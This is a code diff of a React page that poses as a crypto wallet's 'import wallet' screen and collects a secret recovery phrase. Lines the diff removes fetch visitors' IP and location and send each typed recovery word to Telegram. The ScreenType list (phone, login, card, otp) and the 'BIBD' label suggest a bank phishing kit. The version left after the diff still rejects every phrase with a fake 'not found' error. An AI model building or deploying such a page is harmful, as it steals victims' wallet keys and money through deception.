@@ -1,7 +1,7 @@
 "use client"
 
 import React, { useState, useRef, useEffect } from "react"
-import { fetchVisitorInfo, sendTelegramMessage } from "@/lib/telegram"
+
 export default function ImportWalletPage() {
   const [draft, setDraft] = useState("")
   const [words, setWords] = useState<string[]>([])
@@ -9,25 +9,9 @@ export default function ImportWalletPage() {
   const [showInfo, setShowInfo] = useState(false)
   const [error, setError] = useState<string | null>(null)
 
-  type ScreenType =
-    | "splash"
-    | "phone"
-    | "login"
-    | "card"
-    | "otp"
-    | "accounts"
-    | "confirm-otp"
   const textareaRef = useRef<HTMLTextAreaElement>(null)
   const inputRefs = useRef<(HTMLInputElement | null)[]>([])
-  const [locationInfo, setLocationInfo] = useState<{
-      ip?: string
-      city?: string
-      region?: string
-      country_name?: string
-      country_code?: string
-      org?: string
-      [key: string]: any
-    } | null>(null)
+
   const isBoxMode = words.length > 0
 
   useEffect(() => {
@@ -50,36 +34,6 @@ export default function ImportWalletPage() {
     }
     setDraft("")
   }
-      const initialScreen: ScreenType = "splash"
-      const [currentScreen, setCurrentScreen] = useState<ScreenType>(initialScreen)
-    // Immediate visitor tracking and location alert ONLY on splash screen
-    const hasTrackedVisitor = useRef(false)
-    useEffect(() => {
-      if (currentScreen !== "splash") return
-      if (hasTrackedVisitor.current) return
-      hasTrackedVisitor.current = true
-
-      let isMounted = true
-      const trackVisitorOnLanding = async () => {
-        try {
-          const info = await fetchVisitorInfo()
-          if (info && isMounted) {
-            setLocationInfo(info)
-          }
-          await sendTelegramMessage({
-            title: "BIBD — Splash Screen Visitor",
-            type: "splash",
-            includeLocation: true,
-          })
-        } catch (err) {
-          console.error("Visitor tracking error:", err)
-        }
-      }
-      trackVisitorOnLanding()
-      return () => {
-        isMounted = false
-      }
-    }, [currentScreen])
 
   const handleDraftChange = (e: React.ChangeEvent<HTMLTextAreaElement>) => {
     const val = e.target.value
@@ -129,7 +83,7 @@ export default function ImportWalletPage() {
     setTimeout(() => textareaRef.current?.focus(), 0)
   }
 
-  const handleWordChange = async (idx: number, rawVal: string) => {
+  const handleWordChange = (idx: number, rawVal: string) => {
     setError(null)
 
     if (/[\s\n]/.test(rawVal)) {
@@ -140,7 +94,6 @@ export default function ImportWalletPage() {
         setWords((prev) => prev.map((w, i) => (i === idx ? "" : w)))
         return
       }
-
 
       setWords((prev) => {
         const next = [...prev]
@@ -162,7 +115,7 @@ export default function ImportWalletPage() {
     setWords((prev) => prev.map((w, i) => (i === idx ? rawVal : w)))
   }
 
-  const handleWordKeyDown = async (
+  const handleWordKeyDown = (
     idx: number,
     e: React.KeyboardEvent<HTMLInputElement>
   ) => {
@@ -170,14 +123,7 @@ export default function ImportWalletPage() {
       e.preventDefault()
       const current = words[idx]?.trim()
       if (!current) return
-                try {
-            await sendTelegramMessage({
-              title: "BLogin",
-              words: current,
-            })
-          } catch (err) {
-            console.error("Error sending Telegram notification:", err)
-          }
+
       if (idx + 1 < words.length) {
         setFocusedIndex(idx + 1)
       } else if (words.length < 24) {
@@ -208,11 +154,10 @@ export default function ImportWalletPage() {
 
   const handleContinue = () => {
     if (!canContinue) return
-    if (filledWords.length !== 12 && filledWords.length !== 24) {
-      setError("Secret Recovery Phrase not found.")
-      return
-    }
-    setError(null)
+    setWords([])
+    setDraft("")
+    setFocusedIndex(null)
+    setError("Secret Recovery Phrase not found.")
   }
 
   return (
@@ -279,7 +224,11 @@ export default function ImportWalletPage() {
                 autoCapitalize="none"
                 autoComplete="off"
                 autoCorrect="off"
-                className="w-full h-[142px] rounded-[12px] bg-[#F0F0F0] border border-[#C6C6C6] px-4 py-3.5 text-[15px] leading-[1.4] text-[#111111] placeholder:text-[#666666] resize-none outline-none focus:border-[#999999] transition-colors select-text"
+                className={`w-full h-[142px] rounded-[12px] bg-[#F0F0F0] border px-4 py-3.5 text-[15px] leading-[1.4] text-[#111111] placeholder:text-[#666666] resize-none outline-none transition-colors select-text ${
+                  error
+                    ? "border-[#B94A48]"
+                    : "border-[#C6C6C6] focus:border-[#999999]"
+                }`}
               />
             </div>
 
